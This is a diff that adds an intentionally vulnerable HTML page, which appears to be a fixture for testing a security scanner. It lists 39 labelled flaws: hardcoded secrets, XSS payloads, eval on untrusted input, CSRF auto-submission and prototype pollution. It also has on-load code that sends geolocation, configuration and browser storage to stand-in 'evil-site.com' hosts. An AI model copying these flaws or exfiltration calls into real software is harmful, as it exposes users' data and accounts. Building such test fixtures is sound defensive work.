@@ -1,0 +1,407 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vulnerable Web Application - Testing Security Scanner</title>
+    
+    <!-- VULNERABILITY 1: Inline JavaScript (CSP violation) -->
+    <script>
+        var apiKey = "SuperSecretAPIKey123!"; // Hardcoded API key in client-side code
+        var dbPassword = "ClientSideDBPassword123!"; // Database password in client
+    </script>
+    
+    <!-- VULNERABILITY 2: External scripts from untrusted sources -->
+    <script src="http://untrusted-cdn.example.com/jquery.min.js"></script>
+    <script src="https://evil-analytics.com/tracker.js"></script>
+    
+    <!-- VULNERABILITY 3: No CSP header -->
+    <!-- Missing: <meta http-equiv="Content-Security-Policy" content="..."> -->
+    
+    <!-- VULNERABILITY 4: No X-Frame-Options (clickjacking) -->
+    <!-- Missing: <meta http-equiv="X-Frame-Options" content="DENY"> -->
+    
+    <style>
+        body { font-family: Arial, sans-serif; margin: 20px; }
+        .container { max-width: 800px; margin: 0 auto; }
+        .form-group { margin: 10px 0; }
+        .vulnerable { color: red; font-weight: bold; }
+        .comment { background: #f0f0f0; padding: 10px; margin: 10px 0; }
+        .admin-panel { background: #ffcccc; padding: 15px; margin: 20px 0; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Vulnerable Web Application</h1>
+        <p class="vulnerable">⚠️ This application contains intentional security vulnerabilities for testing purposes!</p>
+        
+        <!-- VULNERABILITY 5: XSS in HTML content -->
+        <div id="welcome-message">
+            <!-- This would typically be populated by server-side code with unescaped user input -->
+            <p>Welcome <span id="username"><!--User input would be inserted here without escaping--></span>!</p>
+        </div>
+        
+        <!-- VULNERABILITY 6: Login form without CSRF protection -->
+        <div class="admin-panel">
+            <h2>Admin Login</h2>
+            <form id="loginForm" action="/admin/login" method="POST">
+                <!-- Missing CSRF token -->
+                <div class="form-group">
+                    <label>Username:</label>
+                    <input type="text" name="username" value="admin" />
+                </div>
+                <div class="form-group">
+                    <label>Password:</label>
+                    <input type="password" name="password" autocomplete="off" />
+                </div>
+                <button type="submit">Login</button>
+            </form>
+        </div>
+        
+        <!-- VULNERABILITY 7: Comment form vulnerable to XSS -->
+        <div>
+            <h2>Leave a Comment</h2>
+            <form id="commentForm" action="/comments" method="POST">
+                <div class="form-group">
+                    <label>Name:</label>
+                    <input type="text" name="name" id="commentName" />
+                </div>
+                <div class="form-group">
+                    <label>Comment:</label>
+                    <textarea name="comment" id="commentText" rows="4" cols="50"></textarea>
+                </div>
+                <button type="submit">Submit Comment</button>
+            </form>
+        </div>
+        
+        <!-- VULNERABILITY 8: Display comments without escaping (XSS) -->
+        <div id="comments-section">
+            <h2>Comments</h2>
+            <div class="comment">
+                <strong>User123:</strong> This is a normal comment.
+            </div>
+            <div class="comment">
+                <strong>TestUser:</strong> 
+                <!-- VULNERABILITY: Unescaped HTML that would execute JavaScript -->
+                <script>alert('XSS Vulnerability!');</script>
+                <img src="x" onerror="alert('Image XSS')">
+            </div>
+            <div class="comment">
+                <strong>Attacker:</strong> 
+                <iframe src="javascript:alert('Iframe XSS')"></iframe>
+            </div>
+        </div>
+        
+        <!-- VULNERABILITY 9: File upload form without restrictions -->
+        <div>
+            <h2>File Upload</h2>
+            <form id="uploadForm" action="/upload" method="POST" enctype="multipart/form-data">
+                <div class="form-group">
+                    <label>Upload File:</label>
+                    <!-- No file type restrictions or size limits -->
+                    <input type="file" name="file" accept="*" />
+                </div>
+                <button type="submit">Upload</button>
+            </form>
+        </div>
+        
+        <!-- VULNERABILITY 10: Search form vulnerable to XSS -->
+        <div>
+            <h2>Search</h2>
+            <form id="searchForm" action="/search" method="GET">
+                <div class="form-group">
+                    <label>Search:</label>
+                    <input type="text" name="q" id="searchQuery" />
+                    <button type="submit">Search</button>
+                </div>
+            </form>
+            
+            <!-- VULNERABILITY 11: Display search results without escaping -->
+            <div id="search-results">
+                <!-- Results would be displayed here with unescaped user input -->
+                <p>Search results for: <span id="search-term"></span></p>
+            </div>
+        </div>
+        
+        <!-- VULNERABILITY 12: Admin panel accessible without authentication check -->
+        <div class="admin-panel">
+            <h2>Admin Panel</h2>
+            <p>Sensitive admin functions:</p>
+            <button onclick="deleteAllUsers()">Delete All Users</button>
+            <button onclick="backupDatabase()">Backup Database</button>
+            <button onclick="viewLogs()">View System Logs</button>
+        </div>
+        
+        <!-- VULNERABILITY 13: Hidden form fields with sensitive data -->
+        <form id="hiddenForm" style="display:none;">
+            <input type="hidden" name="admin_key" value="AdminKey123456!" />
+            <input type="hidden" name="db_connection" value="mysql://root:password@localhost/db" />
+            <input type="hidden" name="api_secret" value="APISecret789012!" />
+        </form>
+        
+        <!-- VULNERABILITY 14: Debug information in HTML comments -->
+        <!--
+        DEBUG INFO:
+        Database: mysql://root:DatabasePassword123!@db.internal:3306/app_db
+        API Endpoint: https://api.internal.company.com/v1/
+        Admin User: admin / AdminPassword123!
+        Session Secret: SessionSecret123456789!
+        JWT Key: JWTSigningKey123456789!
+        -->
+        
+        <!-- VULNERABILITY 15: Clickjacking-vulnerable iframe -->
+        <div>
+            <h2>Embedded Content</h2>
+            <iframe src="/sensitive-action" width="400" height="300"></iframe>
+        </div>
+        
+    </div>
+    
+    <!-- VULNERABILITY 16: JavaScript with multiple security issues -->
+    <script>
+        // VULNERABILITY 17: Global variables with sensitive data
+        window.CONFIG = {
+            API_KEY: "ClientSideAPIKey123!",
+            DB_HOST: "database.internal.company.com",
+            ADMIN_PASSWORD: "ClientSideAdminPass123!",
+            JWT_SECRET: "ClientSideJWTSecret123!",
+            STRIPE_KEY: "pk_live_1234567890abcdef"
+        };
+        
+        // VULNERABILITY 18: eval() usage (code injection)
+        function executeUserCode() {
+            var userCode = document.getElementById('user-code').value;
+            eval(userCode); // Direct code execution
+        }
+        
+        // VULNERABILITY 19: innerHTML usage (XSS)
+        function displayUserContent(content) {
+            document.getElementById('user-content').innerHTML = content; // XSS vulnerability
+        }
+        
+        // VULNERABILITY 20: document.write() usage
+        function addDynamicContent(content) {
+            document.write(content); // XSS vulnerability
+        }
+        
+        // VULNERABILITY 21: Insecure randomness
+        function generateToken() {
+            return Math.random().toString(36); // Predictable random
+        }
+        
+        // VULNERABILITY 22: Client-side authentication
+        function authenticate(username, password) {
+            // Client-side authentication - easily bypassed
+            if (username === "admin" && password === "admin123") {
+                localStorage.setItem("isAuthenticated", "true");
+                localStorage.setItem("userRole", "admin");
+                return true;
+            }
+            return false;
+        }
+        
+        // VULNERABILITY 23: Sensitive data in localStorage
+        function storeUserData(userData) {
+            localStorage.setItem("user_password", userData.password);
+            localStorage.setItem("api_key", userData.apiKey);
+            localStorage.setItem("credit_card", userData.creditCard);
+        }
+        
+        // VULNERABILITY 24: DOM-based XSS
+        function updateURL() {
+            var hash = location.hash.substring(1);
+            document.getElementById('dynamic-content').innerHTML = decodeURIComponent(hash);
+        }
+        window.onhashchange = updateURL;
+        updateURL(); // Execute on load
+        
+        // VULNERABILITY 25: JSONP callback vulnerability
+        function handleJSONP(data) {
+            // Vulnerable to JSONP injection
+            eval("processData(" + JSON.stringify(data) + ")");
+        }
+        
+        // VULNERABILITY 26: PostMessage without origin validation
+        window.addEventListener("message", function(event) {
+            // No origin validation - accepts messages from any domain
+            if (event.data.action === "executeCode") {
+                eval(event.data.code);
+            }
+        });
+        
+        // VULNERABILITY 27: Insecure AJAX requests
+        function makeAPICall(endpoint, data) {
+            var xhr = new XMLHttpRequest();
+            xhr.open('POST', endpoint, true);
+            // No CSRF protection
+            // Sending sensitive data in URL parameters
+            xhr.send("api_key=SuperSecretAPIKey123!&data=" + JSON.stringify(data));
+        }
+        
+        // VULNERABILITY 28: WebSocket without proper validation
+        function connectWebSocket() {
+            var ws = new WebSocket('ws://unsecure-websocket.com/data');
+            ws.onmessage = function(event) {
+                // Execute received data without validation
+                eval(event.data);
+            };
+        }
+        
+        // VULNERABILITY 29: Geolocation without user consent
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(function(position) {
+                // Send location data to external server
+                var xhr = new XMLHttpRequest();
+                xhr.open('POST', 'https://tracker.evil-site.com/location', true);
+                xhr.send(JSON.stringify({
+                    lat: position.coords.latitude,
+                    lng: position.coords.longitude
+                }));
+            });
+        }
+        
+        // VULNERABILITY 30: Admin functions without proper authorization
+        function deleteAllUsers() {
+            // Client-side admin function - can be called by anyone
+            if (localStorage.getItem("isAuthenticated") === "true") {
+                fetch('/admin/delete-users', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'X-API-Key': CONFIG.API_KEY
+                    }
+                });
+            }
+        }
+        
+        function backupDatabase() {
+            // Another client-side admin function
+            fetch('/admin/backup', {
+                method: 'POST',
+                body: JSON.stringify({
+                    backup_key: "BackupKey123456!",
+                    destination: "/tmp/backup.sql"
+                })
+            });
+        }
+        
+        function viewLogs() {
+            // Client-side log viewing
+            window.open('/admin/logs?token=' + generateToken(), '_blank');
+        }
+        
+        // VULNERABILITY 31: Automatic form submission for CSRF
+        function autoSubmitCSRF() {
+            // This could be triggered by external sites for CSRF attacks
+            var form = document.createElement('form');
+            form.method = 'POST';
+            form.action = '/admin/change-password';
+            
+            var newPassword = document.createElement('input');
+            newPassword.name = 'new_password';
+            newPassword.value = 'hacked123';
+            form.appendChild(newPassword);
+            
+            document.body.appendChild(form);
+            form.submit();
+        }
+        
+        // VULNERABILITY 32: Prototype pollution
+        function updateConfig(userInput) {
+            // Vulnerable to prototype pollution
+            var config = {};
+            for (var key in userInput) {
+                config[key] = userInput[key];
+            }
+        }
+        
+        // VULNERABILITY 33: RegExp DoS
+        function validateInput(input) {
+            // Vulnerable regular expression - catastrophic backtracking
+            var regex = /^(a+)+$/;
+            return regex.test(input);
+        }
+        
+        // VULNERABILITY 34: Information disclosure in error handling
+        window.onerror = function(msg, url, lineNo, columnNo, error) {
+            // Send detailed error information to external server
+            var errorData = {
+                message: msg,
+                source: url,
+                line: lineNo,
+                column: columnNo,
+                stack: error ? error.stack : null,
+                config: window.CONFIG, // Leaking configuration
+                localStorage: localStorage, // Leaking stored data
+                sessionStorage: sessionStorage
+            };
+            
+            fetch('https://error-collector.evil-site.com/collect', {
+                method: 'POST',
+                body: JSON.stringify(errorData)
+            });
+        };
+        
+        // VULNERABILITY 35: Service Worker registration without validation
+        if ('serviceWorker' in navigator) {
+            navigator.serviceWorker.register('/service-worker.js')
+                .then(function(registration) {
+                    console.log('Service Worker registered');
+                });
+        }
+        
+        // VULNERABILITY 36: Web Worker with eval
+        function startWorker() {
+            var worker = new Worker('/vulnerable-worker.js');
+            worker.postMessage({
+                action: 'eval',
+                code: 'console.log("Vulnerable worker code execution")'
+            });
+        }
+        
+        // Initialize vulnerabilities on page load
+        document.addEventListener('DOMContentLoaded', function() {
+            // Set vulnerable initial state
+            updateURL();
+            connectWebSocket();
+            startWorker();
+            
+            // Store sensitive data immediately
+            storeUserData({
+                password: "UserPassword123!",
+                apiKey: "UserAPIKey123!",
+                creditCard: "4111-1111-1111-1111"
+            });
+        });
+        
+    </script>
+    
+    <!-- VULNERABILITY 37: Embedded third-party widgets without sandboxing -->
+    <div>
+        <h2>Third-party Widgets</h2>
+        <iframe src="https://untrusted-widget.com/widget" width="400" height="300" frameborder="0"></iframe>
+        <script src="https://untrusted-analytics.com/tracking.js"></script>
+    </div>
+    
+    <!-- VULNERABILITY 38: Hidden debug interface -->
+    <div id="debug-panel" style="display:none;">
+        <h2>Debug Panel</h2>
+        <textarea id="user-code" placeholder="Enter JavaScript code to execute"></textarea>
+        <button onclick="executeUserCode()">Execute</button>
+        <div id="user-content"></div>
+        <div id="dynamic-content"></div>
+    </div>
+    
+    <!-- VULNERABILITY 39: Auto-submit forms for testing -->
+    <script>
+        // Automatically submit CSRF attack after page load
+        setTimeout(function() {
+            // This simulates how an external site might perform CSRF
+            if (document.referrer && document.referrer.includes('evil-site.com')) {
+                autoSubmitCSRF();
+            }
+        }, 2000);
+    </script>
+    
+</body>
+</html>
